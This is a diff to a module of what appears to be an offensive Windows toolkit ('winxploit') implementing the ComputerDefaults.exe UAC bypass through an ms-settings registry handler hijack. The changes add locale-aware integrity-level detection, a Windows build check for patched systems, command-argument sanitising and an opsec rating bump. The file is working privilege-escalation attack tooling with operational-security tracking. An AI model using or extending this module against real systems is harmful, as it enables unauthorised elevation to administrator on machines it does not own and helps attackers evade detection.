@@ -58,6 +58,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -65,6 +66,26 @@ from winxploit.core.module_result import (
 
 _REG_KEY = r"HKCU\Software\Classes\ms-settings\Shell\Open\command"
 _DELEGATE_EXECUTE = "DelegateExecute"
+
+# Multi-locale integrity level patterns for whoami /groups output
+_HIGH_INTEGRITY = (
+    "high mandatory level",
+    "hohe verbindlichkeitsstufe",
+    "niveau obligatoire élevé",
+    "nivel obligatorio alto",
+)
+_MEDIUM_INTEGRITY = (
+    "medium mandatory level",
+    "mittlere verbindlichkeitsstufe",
+    "niveau obligatoire moyen",
+    "nivel obligatorio medio",
+)
+_SYSTEM_INTEGRITY = (
+    "system mandatory level",
+    "systemverbindlichkeitsstufe",
+    "niveau obligatoire système",
+    "nivel obligatorio del sistema",
+)
 
 
 class ComputerDefaultsBypass(BaseModule):
@@ -88,7 +109,7 @@ class ComputerDefaultsBypass(BaseModule):
     target_os = ["Windows 10", "Windows 11"]
     required_privileges: list[str] = []
     required_access = RequiredAccess.LOCAL_SHELL
-    opsec_rating = OpsecRating.LOW
+    opsec_rating = OpsecRating.MEDIUM
     opsec_artifacts = [
         "Registry key creation under HKCU\\Software\\Classes\\ms-settings",
         "Process creation (ComputerDefaults.exe, payload)",
@@ -142,6 +163,23 @@ class ComputerDefaultsBypass(BaseModule):
                     details="ComputerDefaults.exe not found on the system",
                 )
 
+            # ComputerDefaults uses the same ms-settings handler as fodhelper.
+            # Check for Windows 11 22H2+ (build >= 22621) where ms-settings
+            # handler hijack was patched.
+            stdout, _, rc = await self._exec(
+                session,
+                'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion" '
+                '/v CurrentBuildNumber',
+            )
+            if rc == 0 and stdout:
+                match = re.search(r"CurrentBuildNumber\s+REG_SZ\s+(\d+)", stdout)
+                if match:
+                    build = int(match.group(1))
+                    if build >= 22621:
+                        return CheckResult.not_vulnerable(
+                            details="ms-settings handler hijack patched in Windows 11 22H2+"
+                        )
+
             return CheckResult.likely_vulnerable(
                 confidence=0.95,
                 details=details,
@@ -161,7 +199,7 @@ class ComputerDefaultsBypass(BaseModule):
         output_lines.append("=" * 70)
         output_lines.append("")
 
-        command = self.get_option("COMMAND")
+        command = sanitize_command_arg(self.get_option("COMMAND"))
 
         try:
             # Pre-flight
@@ -296,12 +334,12 @@ class ComputerDefaultsBypass(BaseModule):
             return False, "Current user is not in the local Administrators group"
 
         lower = stdout.lower()
-        if "high mandatory level" in lower:
+        if any(kw in lower for kw in _HIGH_INTEGRITY):
             return False, "Already running with High integrity"
-        if "system mandatory level" in lower:
+        if any(kw in lower for kw in _SYSTEM_INTEGRITY):
             return False, "Already running as SYSTEM"
 
-        integrity = "Medium" if "medium mandatory level" in lower else "Unknown"
+        integrity = "Medium" if any(kw in lower for kw in _MEDIUM_INTEGRITY) else "Unknown"
 
         stdout, _, rc = await self._exec(
             session,
